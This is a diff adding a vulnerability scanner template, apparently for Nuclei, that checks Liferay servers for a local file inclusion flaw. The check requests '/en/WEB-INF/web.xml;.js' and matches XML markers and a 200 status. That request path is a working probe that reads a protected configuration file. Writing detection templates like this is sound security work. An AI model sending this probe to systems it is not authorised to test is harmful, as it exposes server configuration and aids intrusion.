@@ -1,0 +1,29 @@
+id: liferay-resource-leak
+info:
+  name: Liferay - Local File Inclusion
+  severity: high
+  tags:
+  - liferay
+  - lfi
+  - j2ee
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/en/WEB-INF/web.xml;.js'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <web-app id=
+    - <?xml
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/xml
+  - type: status
+    status:
+    - 200
